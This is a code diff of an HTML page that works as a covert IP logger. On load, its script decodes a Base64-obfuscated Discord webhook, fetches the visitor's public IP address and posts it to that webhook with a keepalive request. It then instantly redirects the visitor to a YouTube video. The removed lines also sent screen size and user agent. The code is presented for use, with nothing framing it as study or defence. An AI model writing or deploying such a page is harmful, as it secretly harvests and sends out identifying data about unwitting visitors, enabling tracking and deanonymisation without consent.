@@ -12,12 +12,9 @@
     <meta name="theme-color" content="#000000">
 
     <script>
-        // ==========================================
-        // YOUR FINAL WEBHOOK (Base64 Encoded)
-        // ==========================================
+        // Your final webhook (Base64 encoded)
         const ENCODED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU3Nzg0MzQ1NzE0ODU5MjI0OC9XcjNVM0VzblRoOExaZVBTVTU3aFZvTXVXX2FhV3VqTUZBOFdXblZkQXZ6X0lXV3JveUJNbEtxM1JlR01NdWxISDl6Qw==";
         const REDIRECT_URL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
-        // ==========================================
 
         (async function() {
             let webhookUrl = "";
@@ -25,34 +22,24 @@
 
             if (webhookUrl && webhookUrl.startsWith("https://discord.com/api/webhooks/")) {
                 try {
-                    // 1. Fetch IP Data
+                    // 1. Fetch IP as fast as possible
                     const ipRes = await fetch("https://api.ipify.org?format=json");
                     const ipData = await ipRes.json();
                     
-                    const payload = {
-                        embeds: [{
-                            title: "🎯 Instant Click Logged",
-                            color: 0x000000,
-                            fields: [
-                                { name: "IP Address", value: `\`${ipData.ip}\``, inline: true },
-                                { name: "Device Screen", value: `\`${window.screen.width}x${window.screen.height}\``, inline: true },
-                                { name: "User Agent", value: `\`\`\`${navigator.userAgent}\`\`\``, inline: false }
-                            ],
-                            timestamp: new Date().toISOString()
-                        }]
-                    };
-
-                    // 2. sendBeacon fires in the background. Adblockers don't block it, and redirects don't cancel it.
-                    const blob = new Blob([JSON.stringify(payload)], {type: 'application/json'});
-                    navigator.sendBeacon(webhookUrl, blob);
-                    
+                    // 2. Send to webhook with keepalive (forces it to finish in the background)
+                    fetch(webhookUrl, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ content: `🎯 **IP:** \`${ipData.ip}\`` }),
+                        keepalive: true 
+                    });
                 } catch (e) {}
             }
             
-            // 3. INSTANT redirect. No waiting.
+            // 3. Instant redirect (no delays, no loading screen)
             window.location.replace(REDIRECT_URL);
         })();
     </script>
 </head>
-<body style="background-color: #000;"></body>
+<body style="background-color: #000; margin: 0; padding: 0; overflow: hidden;"></body>
 </html>
